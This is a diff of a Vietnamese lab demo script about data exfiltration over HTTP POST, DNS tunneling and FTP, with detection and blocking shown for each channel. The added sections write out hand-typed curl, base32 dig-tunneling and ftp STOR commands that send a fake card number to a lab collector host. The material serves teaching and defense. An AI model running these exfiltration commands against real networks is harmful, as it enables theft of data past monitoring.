@@ -20,12 +20,18 @@ gì. Mạch kể của mỗi kênh: **ctrl (dữ liệu lọt + phát hiện) �
 
 **Chạy trước (để video gọn):**
 ```bash
-# VICTIM: sinh dữ liệu giả một lần
+# VICTIM: sinh dữ liệu giả một lần (payload lớn cho bản tự động)
 python3 exfil/common/datagen.py
+
+# VICTIM: một "bí mật" giả nhỏ, DỄ ĐỌC, cho phần gõ tay (dữ liệu giả, lab cô lập)
+printf 'name=Nguyen Van A;card=4111111111111111;pw=hunter2\n' > /tmp/secret.txt
 
 # GW-watch: theo dõi cảnh báo lab theo thời gian thực (để nguyên suốt buổi quay)
 sudo tail -f /var/log/suricata/fast.log | grep --line-buffered -E 'SID|100000|10000'
 ```
+
+**Mở Wireshark trên Gateway** (hoặc `tcpdump -i any -n`), lọc theo kênh đang quay
+(`http`, `dns`, hay `ftp.command`) — để lúc gõ tay thấy ngay gói tin thật.
 
 **Lưu ý DNS:** `lab.env` đã đặt `DNS_MAX_BYTES=2048` nên kênh DNS chỉ gửi ~2 KB
 (~54 truy vấn) — demo chạy trong ~1 phút thay vì nhiều giờ nếu gửi full 1 MB. Giữ nguyên.
@@ -39,15 +45,18 @@ python3 analysis/scripts/compute_metrics.py /var/log/exfil-lab/pcap/*.pcap --csv
 
 ---
 
-## Bố cục video (gợi ý ~10–12 phút)
+## Bố cục video (gợi ý ~11–13 phút)
+
+Mỗi kênh đi theo mạch **thủ công (cơ chế khai thác, gõ tay + Wireshark) → tự động/evasion
+(quy mô lớn) → block (bị chặn)** để vừa lộ rõ cơ chế vừa khoe phần nhóm tự viết.
 
 | Cảnh | Nội dung | Thời lượng |
 |---|---|---|
 | 1 | Giới thiệu mô hình 3 máy | 45s |
 | 2 | Nghiệm thu lab (verify) | 30s |
-| 3 | Kênh HTTP POST: ctrl → block (Squid) | 2 phút |
-| 4 | Kênh DNS Tunneling: ctrl → block (RPZ) | 2.5 phút |
-| 5 | Kênh FTP Upload: ctrl → block (iptables) | 2 phút |
+| 3 | HTTP POST: thủ công → tự động → block (Squid) | 2.5 phút |
+| 4 | DNS Tunneling: thủ công → tự động → block (RPZ) | 3 phút |
+| 5 | FTP Upload: thủ công → tự động → block (iptables) | 2.5 phút |
 | 6 | False positive (traffic nền) | 1 phút |
 | 7 | Tổng hợp số liệu & kết luận | 1.5 phút |
 
@@ -72,12 +81,31 @@ bash scripts/verify.sh gateway
 
 ---
 
-## Cảnh 3 — HTTP POST (2 phút)
+## Cảnh 3 — HTTP POST (2.5 phút)
 
-### 3a. CTRL — dữ liệu lọt qua + phát hiện
+### 3a. THỦ CÔNG — cơ chế khai thác (gõ tay, thấy rõ dữ liệu giấu ở đâu)
+- **GW-mode:** `sudo bash lab/gateway/set-mode.sh ctrl`
+- **VICTIM — giấu bí mật thẳng trong body một POST (trông như web bình thường):**
+```bash
+curl -s -X POST -H "X-Exfil-Session: demo-http" -H "X-Exfil-Final: 1" \
+     --data-binary @/tmp/secret.txt http://10.10.20.10:8080/upload
+```
+- **(tuỳ chọn) giấu trong header hoặc cookie:**
+```bash
+curl -s -X POST -H "X-Exfil-Session: demo-h2" -H "X-Exfil-Final: 1" \
+     -H "X-Exfil-Data: $(base64 -w0 /tmp/secret.txt)" http://10.10.20.10:8080/upload
+curl -s -X POST -H "X-Exfil-Session: demo-h3" -H "X-Exfil-Final: 1" \
+     -H "Cookie: exfil=$(base64 -w0 /tmp/secret.txt)" http://10.10.20.10:8080/upload
+```
+- **Chỉ vào:** trong **Wireshark**, mở gói POST → thấy chuỗi `card=4111...` ngay trong
+  body/header/cookie. Receiver trả JSON kèm số byte và `sha256` của đúng dữ liệu vừa nhận
+  (muốn hiện `match:true` thì thêm `-H "X-Exfil-Sha256: $(sha256sum /tmp/secret.txt | cut -d' ' -f1)"`).
+- **Thuyết minh:** "Dữ liệu nhạy cảm nằm gọn trong một request POST trông vô hại —
+  trường bị khai thác là body, header hoặc cookie."
+
+### 3b. TỰ ĐỘNG + EVASION — kẻ tấn công làm thật ở quy mô lớn
 - **GW-mode:**
 ```bash
-sudo bash lab/gateway/set-mode.sh ctrl
 sudo bash lab/gateway/capture.sh timed http evasion ctrl 01 60
 ```
 - **VICTIM (chạy ngay khi capture bắt đầu):**
@@ -94,12 +122,17 @@ tail -n 3 /var/log/exfil-lab/http-receiver.log
   ráp lại đúng, hash khớp — dữ liệu đã lọt. Nhưng Suricata vẫn bắt được đặc trưng tần
   suất: một nguồn bắn hàng loạt POST trong thời gian ngắn."
 
-### 3b. BLOCK — Squid chặn
+### 3c. BLOCK — Squid chặn
 - **GW-mode:**
 ```bash
 sudo bash lab/gateway/set-mode.sh block
 ```
-- **VICTIM — thử baseline (nguyên file > 64 KB):**
+- **VICTIM — gõ lại lệnh thủ công + thử baseline (nguyên file > 64 KB):**
+```bash
+# cùng lệnh curl thủ công ở 3a -> giờ bị chặn
+curl -s -X POST -H "X-Exfil-Session: demo-blk" -H "X-Exfil-Final: 1" \
+     --data-binary @/tmp/secret.txt http://10.10.20.10:8080/upload
+```
 ```bash
 bash exfil/run_scenario.sh http baseline
 ```
@@ -115,12 +148,28 @@ sudo tail -n 5 /var/log/squid/access.log
 
 ---
 
-## Cảnh 4 — DNS Tunneling (2.5 phút)
+## Cảnh 4 — DNS Tunneling (3 phút)
 
-### 4a. CTRL — tunneling + entropy lộ
+### 4a. THỦ CÔNG — cơ chế khai thác (mã hoá bí mật thành nhãn tên miền)
+- **GW-mode:** `sudo bash lab/gateway/set-mode.sh ctrl`
+- **VICTIM — mã hoá base32 rồi gửi một truy vấn tunneling bằng `dig`:**
+```bash
+SECRET=$(echo -n 'card=4111111111111111' | base32 | tr -d '=' | tr 'A-Z' 'a-z')
+echo "$SECRET"
+dig +short 0000.$SECRET.demo.tunnel.lab @10.10.10.1
+```
+- **EXT — tái dựng chính "bí mật" vừa gửi:**
+```bash
+python3 lab/external/dns/reconstruct_dns.py /var/log/named/query.log --zone tunnel.lab
+```
+- **Chỉ vào:** trong **Wireshark** thấy truy vấn có nhãn dài loằng ngoằng; reconstruct in
+  lại đúng `card=4111...`.
+- **Thuyết minh:** "DNS sinh ra để phân giải tên, nhưng mình nhét dữ liệu đã mã hoá
+  base32 vào nhãn con — biến nó thành kênh lén. Trường bị khai thác là subdomain."
+
+### 4b. TỰ ĐỘNG — gửi cả tệp qua DNS
 - **GW-mode:**
 ```bash
-sudo bash lab/gateway/set-mode.sh ctrl
 sudo bash lab/gateway/capture.sh timed dns baseline ctrl 01 60
 ```
 - **VICTIM:**
@@ -138,15 +187,15 @@ python3 lab/external/dns/reconstruct_dns.py /var/log/named/query.log --zone tunn
   qua resolver nội bộ. External ghép các đoạn, hash khớp. Tên truy vấn dài và entropy
   cao bất thường — đó là tín hiệu phát hiện."
 
-### 4b. BLOCK — RPZ trả NXDOMAIN
+### 4c. BLOCK — RPZ trả NXDOMAIN
 - **GW-mode:**
 ```bash
 sudo bash lab/gateway/set-mode.sh block
 ```
-- **VICTIM — chứng minh RPZ chặn nhưng domain hợp lệ vẫn chạy:**
+- **VICTIM — gõ lại đúng truy vấn thủ công ở 4a + domain hợp lệ:**
 ```bash
-dig +short test123.tunnel.lab @10.10.10.1      # ky vong: rong (NXDOMAIN)
-dig +short lab.internal @10.10.10.1            # ky vong: van tra loi
+dig +short 0000.$SECRET.demo.tunnel.lab @10.10.10.1   # ky vong: rong (NXDOMAIN)
+dig +short lab.internal @10.10.10.1                     # ky vong: van tra loi
 ```
 - **Chỉ vào:** `tunnel.lab` ra NXDOMAIN, `lab.internal` vẫn có đáp án.
 - **Thuyết minh:** "Bật chặn: resolver nội bộ áp RPZ, trả NXDOMAIN cho mọi tên thuộc
@@ -154,7 +203,7 @@ dig +short lab.internal @10.10.10.1            # ky vong: van tra loi
   vụ trong whitelist vẫn phân giải bình thường. iptables đồng thời chặn DNS gửi thẳng ra
   ngoài để Victim không vòng qua resolver khác."
 
-### 4c. (tuỳ chọn) Bằng chứng entropy offline
+### 4d. (tuỳ chọn) Bằng chứng entropy offline
 - **GW:**
 ```bash
 python3 analysis/entropy_dns.py $ZEEK_HOME/logs/current/dns.log
@@ -164,12 +213,27 @@ python3 analysis/entropy_dns.py $ZEEK_HOME/logs/current/dns.log
 
 ---
 
-## Cảnh 5 — FTP Upload (2 phút)
+## Cảnh 5 — FTP Upload (2.5 phút)
 
-### 5a. CTRL — STOR thành công
+### 5a. THỦ CÔNG — cơ chế khai thác (gõ từng lệnh FTP)
+- **GW-mode:** `sudo bash lab/gateway/set-mode.sh ctrl`
+- **VICTIM — một phiên FTP thủ công, thấy rõ USER/PASS/PASV/STOR:**
+```bash
+ftp -nv 10.10.20.10 <<'EOF'
+user labftp ftp_lab_only
+passive
+put /tmp/secret.txt
+bye
+EOF
+```
+- **Chỉ vào:** trong **Wireshark** (lọc `ftp`) thấy lệnh cleartext `STOR secret.txt` và
+  phản hồi `226 Transfer complete`.
+- **Thuyết minh:** "FTP dễ quan sát nhất: lệnh cleartext, mẫu STOR rất đặc trưng. Lạm
+  dụng đúng chức năng — overt misuse. Trường bị khai thác là nội dung file qua STOR."
+
+### 5b. TỰ ĐỘNG — gửi payload lớn + so hash
 - **GW-mode:**
 ```bash
-sudo bash lab/gateway/set-mode.sh ctrl
 sudo bash lab/gateway/capture.sh timed ftp baseline ctrl 01 60
 ```
 - **VICTIM:**
@@ -185,14 +249,19 @@ cat $ZEEK_HOME/logs/current/ftp.log | grep STOR
 - **Thuyết minh:** "FTP là kênh dễ quan sát nhất: lệnh cleartext, mẫu STOR rõ ràng.
   Chưa chặn thì file lên trọn vẹn, hash khớp."
 
-### 5b. BLOCK — iptables chặn ở bắt tay TCP
+### 5c. BLOCK — iptables chặn ở bắt tay TCP
 - **GW-mode:**
 ```bash
 sudo bash lab/gateway/set-mode.sh block
 ```
-- **VICTIM:**
+- **VICTIM — gõ lại phiên FTP thủ công ở 5a → treo/timeout ngay:**
 ```bash
-bash exfil/run_scenario.sh ftp baseline
+ftp -nv 10.10.20.10 <<'EOF'
+user labftp ftp_lab_only
+passive
+put /tmp/secret.txt
+bye
+EOF
 ```
 - **GW-mode — đếm gói bị drop:**
 ```bash
